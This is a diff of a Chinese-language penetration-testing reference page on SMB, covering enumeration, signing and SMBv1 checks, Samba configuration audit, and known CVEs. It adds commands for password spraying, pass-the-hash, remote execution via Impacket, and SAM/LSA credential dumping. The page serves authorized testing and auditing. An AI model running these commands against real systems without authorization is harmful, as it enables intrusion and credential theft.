@@ -1,6 +1,6 @@
 ---
 title: SMB
-description: SMB 协议版本与签名识别、空会话/共享枚举、认证后检查与常见配置缺陷速查。
+description: SMB 协议方言与签名识别、空会话/共享/RPC 枚举、认证后检查与配置审计速查。
 aliases: [CIFS, Microsoft-DS, Server Message Block]
 ports:
   - number: 445
@@ -16,122 +16,259 @@ priority: core
 
 ## 基本信息
 
-SMB（Server Message Block）是 Windows 及 Samba 网络中用于文件共享、打印机共享与命名管道（Named Pipes）通信的协议。
+SMB（Server Message Block）是 Windows 与 Samba 网络中用于文件共享、打印机共享及命名管道（Named Pipes，承载 MSRPC）通信的核心协议。
 
-| 端口 | 协议 | 说明 |
+| 端口 | 协议/承载方式 | 说明 |
 |---|---|---|
-| TCP/445 | Direct Hosted SMB (`microsoft-ds`) | SMBv2/SMBv3 及现代 Windows 默认端口，直接运行在 TCP 之上 |
-| TCP/139 | NetBIOS Session Service (`netbios-ssn`) | 通过 NetBIOS 会话服务承载 SMBv1/CIFS 通信 |
+| TCP/445 | Direct Hosted SMB (`microsoft-ds`) | 直接运行在 TCP 之上的 SMBv2/SMBv3（Windows 2000 及之后默认） |
+| TCP/139 | NetBIOS Session Service (`netbios-ssn`) | 通过 NetBIOS 会话层承载 SMBv1/CIFS 通信 |
 
-- **跨栏目边界**：SMB 服务识别、匿名/空会话、共享枚举与 SMB 配置检查归属本页；域用户/组与 Kerberos/NTLM 认证路径见 [Active Directory](/docs/active-directory)。
+常见协议方言（Dialect）：`NT LM 0.12`（SMBv1）、`2.0.2` / `2.1`（SMBv2）、`3.0` / `3.0.2` / `3.1.1`（SMBv3，支持 AES 加密与压缩）。
+
+- **跨栏目边界**：SMB 服务识别、空会话/匿名访问、共享权限、消息签名与 SMB 专属配置审计归属本页；域内 Kerberos 票据、NTLM 中继链与 AD 横向路径见 [Active Directory](/docs/active-directory)。
 
 ## 枚举
 
-### 服务识别与方言探测
-
-使用 Nmap 识别端口服务及目标支持的 SMB 方言（SMBv1 / SMBv2 / SMBv3）：
+### 扫描 SMB 端口、方言与签名策略
 
 ~~~console
 $ nmap -p139,445 -sV TARGET
 $ nmap -p445 --script smb-protocols,smb-security-mode,smb2-security-mode TARGET
 ~~~
 
-- `smb-protocols`：探测目标支持的协议方言（`NT LM 0.12 (SMBv1)`、`2.0.2`、`2.1`、`3.0`、`3.0.2`、`3.1.1`），若启用 SMBv1 会标示为不安全。
-- `smb-security-mode` / `smb2-security-mode`：检查质询/响应认证方式与消息签名（Message Signing）策略（`required` 或 `supported but not required`）。
+- `smb-protocols`：探测目标支持的 SMBv1 / SMBv2 / SMBv3 方言列表，若检测到 SMBv1 会标示为不安全。
+- `smb-security-mode` / `smb2-security-mode`：检查认证模式与消息签名（Message Signing）策略是否强制启用。
 
-使用 NetExec 快速读取主机名、域名、系统版本及签名/SMBv1 状态：
+使用 NetExec 快速获取主机名、域名、系统版本、SMBv1 与签名状态：
 
 ~~~console
 $ netexec smb TARGET
+
+SMB         192.0.2.10      445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:EXAMPLE) (signing:True) (SMBv1:False)
 ~~~
 
-### 匿名与空会话共享枚举
+重点关注输出字段：
+- `signing:True` / `signing:False`：表示是否强制要求 SMB 消息签名（非域控主机默认常为 `False`）。
+- `SMBv1:True`：表示仍启用已淘汰的 SMBv1 协议。
+- `domain:` 与 `name:`：确认目标属于工作组还是 Active Directory 域。
 
-列出无需凭据即可访问的共享列表（空会话 / Guest 访问）：
+### 匿名与空会话枚举
+
+先测试无凭据（Null Session / Guest）状态下的共享暴露与信息泄露：
 
 ~~~console
 $ smbclient -N -L //TARGET
+$ smbmap -H TARGET
 $ netexec smb TARGET -u '' -p '' --shares
 $ netexec smb TARGET -u 'guest' -p '' --shares
 ~~~
 
-- `-N`：不提示输入密码，以空会话连接；`-L`：列出目标暴露的共享名（如 `ADMIN$`、`C$`、`IPC$` 及自定义业务共享）。
-- 使用 Nmap 脚本枚举共享并区分匿名可读与受限共享：
+- `-N`：不提示输入密码，尝试空会话；`-L`：列出目标共享列表（如 `ADMIN$`、`C$`、`IPC$` 及自定义共享）。
+- 使用 Nmap 脚本区分匿名可读与受限共享：
 
 ~~~console
 $ nmap -p445 --script smb-enum-shares TARGET
 ~~~
 
-### 连接共享与列举文件
+使用 `enum4linux-ng` 进行一站式空会话/认证后信息聚合（涵盖共享、用户、组、密码策略与 RID 爆破）：
 
-确认可读或可写共享后，使用 `smbclient` 交互访问或执行单次命令：
+~~~console
+$ enum4linux-ng -A TARGET
+$ enum4linux-ng -A -u USER -p 'PASSWORD' TARGET
+~~~
+
+- `-A`：执行全量常规枚举（用户、组、共享、策略、OS 信息）；可附加 `-oJ out.json` 或 `-oY out.yaml` 导出结构化结果。
+
+### 通过命名管道（`rpcclient`）枚举用户与策略
+
+当目标允许匿名连接 `IPC$` 或已获取低权限凭据时，可通过 SMB 命名管道上的 RPC 接口查询域/本地用户与密码策略：
+
+~~~console
+$ rpcclient -U "" -N TARGET
+
+rpcclient $> srvinfo
+rpcclient $> enumdomusers
+rpcclient $> enumdomgroups
+rpcclient $> getdompwinfo
+rpcclient $> quit
+~~~
+
+常用 `rpcclient` 交互命令：
+
+| 命令 | 用途 |
+|---|---|
+| `srvinfo` | 获取服务器平台、版本与角色标识 |
+| `enumdomusers` | 枚举用户列表及对应 RID（如 `user:[admin] rid:[0x1f4]`） |
+| `queryuser <rid>` | 查询指定 RID 用户的详细信息（描述字段常含备注线索） |
+| `enumdomgroups` | 枚举用户组及 RID |
+| `querygroupmem <rid>` | 查询指定组内的成员 RID 列表 |
+| `getdompwinfo` | 获取密码复杂度与最小长度策略 |
+| `lookupnames <name>` | 将用户名解析为 SID |
+| `lookupsids <sid>` | 将 SID 解析为用户名 |
+
+单行非交互执行：
+
+~~~console
+$ rpcclient -U "" -N TARGET -c "enumdomusers;getdompwinfo"
+~~~
+
+### 连接共享与批量文件操作
+
+使用 `smbclient` 连接指定共享并浏览/下载文件：
 
 ~~~console
 $ smbclient -N //TARGET/SHARE
 
 smb: \> dir
-smb: \> cd subdir
-smb: \> get config.xml
+smb: \> cd backups
+smb: \> prompt OFF
+smb: \> recurse ON
+smb: \> mget *
 smb: \> quit
 ~~~
 
-- `smbclient` 常用会话命令：`dir` / `ls`（列目录）、`cd <dir>`（切换目录）、`get <file>`（下载文件）、`mget *`（批量下载，可先执行 `prompt OFF` 关闭逐个确认）、`put <file>`（上传写入）。
-- 若需通过 `SMB` 命名管道枚举用户信息，使用 `rpcclient`（依赖 `IPC$` 空会话或有效凭据）：
+常用 `smbclient` 会话命令：
+
+| 命令 | 用途 |
+|---|---|
+| `dir` / `ls` | 列出当前远程目录文件与权限属性 |
+| `cd <dir>` | 切换远程工作目录 |
+| `lcd <dir>` | 切换本地工作目录 |
+| `get <remote> [local]` | 下载单个文件 |
+| `mget <pattern>` | 批量下载匹配文件（配合 `prompt OFF` 与 `recurse ON` 递归下载） |
+| `mask <pattern>` | 设置 `mget` 文件名过滤通配符 |
+| `allinfo <file>` | 查看文件完整属性及 NTFS Alternate Data Streams（ADS） |
+
+- **有状态副作用命令**：`put <local> [remote]`（上传覆盖）、`del <file>`（删除文件）、`mkdir <dir>` / `rmdir <dir>`（创建/删除目录）。只读审计阶段避免执行写入或删除操作。
+
+使用 `smbmap` 递归列出目录树或按关键字搜索/下载文件：
 
 ~~~console
-$ rpcclient -U "" -N TARGET -c "enumdomusers;enumdomgroups;getdompwinfo"
+$ smbmap -H TARGET -u USER -p 'PASSWORD' -R SHARE
+$ smbmap -H TARGET -u USER -p 'PASSWORD' --download 'SHARE\path\config.xml'
 ~~~
 
-### 认证后共享与权限检查
+也可以在本地 Linux 挂载 SMB 共享以便使用 `grep` / `find` 检索（建议加 `ro` 只读选项）：
 
-获取有效凭据或 NTLM Hash 后，检查当前账户对各个共享的 `READ` / `WRITE` 权限：
+~~~console
+$ sudo mkdir -p /mnt/smb
+$ sudo mount -t cifs //TARGET/SHARE /mnt/smb -o username=USER,password='PASSWORD',ro
+~~~
+
+### 认证后枚举（凭据与 Pass-the-Hash）
+
+获取有效域或本地凭据（或 NTLM Hash）后，枚举共享权限、用户、组、密码策略与当前会话：
 
 ~~~console
 $ netexec smb TARGET -u USER -p 'PASSWORD' --shares
 $ netexec smb TARGET -u USER -p 'PASSWORD' --shares --filter-shares READ
-$ netexec smb TARGET -u USER -H 'LM_HASH:NT_HASH' --shares
+$ netexec smb TARGET -u USER -H 'NT_HASH' --shares
+$ netexec smb TARGET -u USER -p 'PASSWORD' --users --groups --pass-pol
+$ netexec smb TARGET -u USER -p 'PASSWORD' --rid-brute
+$ netexec smb TARGET -u USER -p 'PASSWORD' --sessions --loggedon-users
 ~~~
 
-使用 `smbclient` 以域账户连接指定共享：
+使用 NetExec 的 `spider_plus` 模块遍历所有可读共享并筛选/下载特定文件：
 
 ~~~console
-$ smbclient //TARGET/SHARE -U 'DOMAIN\USER%PASSWORD'
+$ netexec smb TARGET -u USER -p 'PASSWORD' -M spider_plus -o READ_ONLY=true
 ~~~
 
-- 重点关注非默认业务共享上的配置文件、脚本、备份文件及可写目录权限。
-
-## 漏洞与配置发现
+## 漏洞发现
 
 ### SMB 消息签名未强制要求
 
-当 `smb2-security-mode` 或 `netexec smb TARGET` 显示 `signing:False`（即消息签名仅支持但未强制要求 `message signing enabled but not required`）时，目标在未签名连接中无法校验请求完整性，存在被中间人或 NTLM Relay 转发认证的风险。
+当 `smb2-security-mode` 或 `netexec smb TARGET` 显示 `signing:False`（即仅支持签名但未设为 `required`）时，未要求签名的 SMB 服务端无法阻止攻击者将捕获的 NTLM 认证请求中继（NTLM Relay）到该目标执行操作。
 
-- **核对方式**：查看 `nmap -p445 --script smb2-security-mode TARGET` 输出中的 `Message signing enabled and required` 状态。
+- 核对指令：
 
-### SMBv1 启用与已知高危漏洞核对
+~~~console
+$ nmap -p445 --script smb2-security-mode TARGET
+$ netexec smb TARGET --gen-relay-list relay-targets.txt
+~~~
 
-若 `smb-protocols` 显示目标仍启用 `NT LM 0.12 (SMBv1)`，需进一步核查补丁状态：
+### SMBv1 启用与高危漏洞核对
+
+若 `smb-protocols` 发现目标仍启用 `NT LM 0.12 (SMBv1)`，应检查是否受以下已知高危漏洞影响：
 
 ~~~console
 $ nmap -p445 --script smb-vuln-ms17-010 TARGET
+$ nmap -p445 --script smb-vuln-cve-2017-7494 TARGET
 ~~~
 
-| 漏洞编号 | 适用组件与条件 | 说明 |
+| 漏洞编号 | 受影响组件与版本 | 触发前提与影响 |
 |---|---|---|
-| MS17-010 (`CVE-2017-0144`) | 未打补丁的 Windows SMBv1 服务 | 影响启用 SMBv1 且未安装 2017 年 3 月安全更新的系统 |
-| SMBGhost (`CVE-2020-0796`) | Windows 10 / Server 1903、1909 SMBv3.1.1 | 启用 SMBv3 压缩功能且未安装 2020 年 3 月补丁时受影响 |
-| SambaCry (`CVE-2017-7494`) | Samba 3.5.0 至 4.6.4 之前版本 | 需同时存在可写共享且服务端未禁用加载共享库路径 |
+| MS17-010 (`CVE-2017-0144`) | Windows XP 至 Server 2016（未安装 2017-03 更新） | 必须启用 SMBv1 且可通过 `IPC$` 访问未打补丁的 SMBv1 事务处理路径 |
+| SMBGhost (`CVE-2020-0796`) | Windows 10 / Server 1903、1909 | 必须支持 SMBv3.1.1 且启用压缩功能（2020-03 更新前） |
+| SambaCry (`CVE-2017-7494`) | Samba 3.5.0 至 4.6.4 之前版本（4.4.14 / 4.5.10 前） | 需要存在可写共享，且服务端可从共享路径加载恶意共享库 |
 
-### 过度开放的管理与业务共享
+### Samba 服务端配置核对（有配置读取权限时）
 
-检查以下高风险共享配置：
-1. 匿名或低权限域用户（如 `Authenticated Users` / `Everyone`）对业务共享拥有 `WRITE` 权限。
-2. 非管理员账户意外可访问 `ADMIN$`、`C$` 等管理共享。
-3. 共享中存放明文凭据、部署脚本（如 `SYSVOL` / `NETLOGON` 中的组策略脚本）或虚拟机镜像。
+检查 `/etc/samba/smb.conf` 中的全局与共享段落配置：
 
-## 相关工具
+~~~ini
+[global]
+   server min protocol = SMB2_02
+   server signing = mandatory
+   map to guest = Never
+   restrict anonymous = 2
 
-- [Nmap](/docs/tools/scanning/nmap)
-- [NetExec](/docs/tools/services/netexec)
-- [Impacket](/docs/tools/active-directory/impacket)
-- [smbclient 官方手册](https://www.samba.org/samba/docs/current/man-html/smbclient.1.html)
+[public]
+   guest ok = no
+   read only = yes
+   writable = no
+~~~
+
+- `map to guest = Bad User` + `guest ok = yes`：不存在的用户名会静默回退为 Guest 匿名访问共享。
+- `server min protocol = NT1`：允许协商不安全的 SMBv1 方言。
+- `server signing = auto` 或 `disabled`：未强制消息签名。
+
+### 管理共享与敏感文件暴露
+
+重点排查：
+1. 低权限或匿名账户对业务共享拥有 `WRITE` 权限（可能被用于放置诱饵文件或写入配置）。
+2. `SYSVOL` / `NETLOGON` 中的脚本、组策略或遗留配置文件，以及业务共享中的 `.kdbx`、`.vhdx`、`web.config`、`unattend.xml` 等。
+3. 确认当前账户是否能访问 `ADMIN$` 或 `C$`（通常意味着目标主机本地管理员权限，可提示 NetExec 输出 `(Pwn3d!)`）。
+
+## 利用与授权验证
+
+### 凭据验证与密码喷洒
+
+先通过单组凭据或密码策略（`--pass-pol`）确认账户锁定阈值，再控制速率进行凭据验证：
+
+~~~console
+$ netexec smb TARGET -u users.txt -p 'Winter2026!' --continue-on-success
+$ hydra -l USER -P passwords.txt smb://TARGET
+~~~
+
+### 认证后远程执行与凭据读取（需目标本地管理员权限）
+
+当已验证的账户（或 NTLM Hash）在目标主机拥有本地管理员权限（可访问 `ADMIN$` / `C$`）时，可通过以下标准接口进行授权验证：
+
+~~~console
+$ impacket-psexec DOMAIN/USER:'PASSWORD'@TARGET
+$ impacket-smbexec DOMAIN/USER:'PASSWORD'@TARGET
+$ impacket-wmiexec DOMAIN/USER:'PASSWORD'@TARGET
+~~~
+
+使用 Pass-the-Hash（`-hashes LM:NT`）：
+
+~~~console
+$ impacket-wmiexec -hashes :NT_HASH DOMAIN/USER@TARGET
+~~~
+
+使用 NetExec 执行单条命令或提取本地 SAM/LSA 凭据：
+
+~~~console
+$ netexec smb TARGET -u USER -p 'PASSWORD' -x 'whoami'
+$ netexec smb TARGET -u USER -p 'PASSWORD' --sam
+$ netexec smb TARGET -u USER -p 'PASSWORD' --lsa
+~~~
+
+## 参考资料
+
+- [Microsoft MS-SMB2 协议规范](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-smb2/)：SMB2/SMB3 协议方言与消息签名机制。
+- [Nmap SMB NSE 脚本](https://nmap.org/nsedoc/scripts/)：`smb-protocols`、`smb-security-mode`、`smb2-security-mode`、`smb-enum-shares`、`smb-vuln-ms17-010`。
+- [Samba `smb.conf(5)` 官方手册](https://www.samba.org/samba/docs/current/man-html/smb.conf.5.html) · [`smbclient(1)` 手册](https://www.samba.org/samba/docs/current/man-html/smbclient.1.html)。
+- [Microsoft MS17-010](https://learn.microsoft.com/en-us/security-updates/securitybulletins/2017/ms17-010) · [CVE-2020-0796](https://www.cve.org/CVERecord?id=CVE-2020-0796) · [Samba CVE-2017-7494](https://www.samba.org/samba/security/CVE-2017-7494.html)。
+- [相关工具：Nmap](/docs/tools/scanning/nmap) · [NetExec](/docs/tools/services/netexec) · [Impacket](/docs/tools/active-directory/impacket)
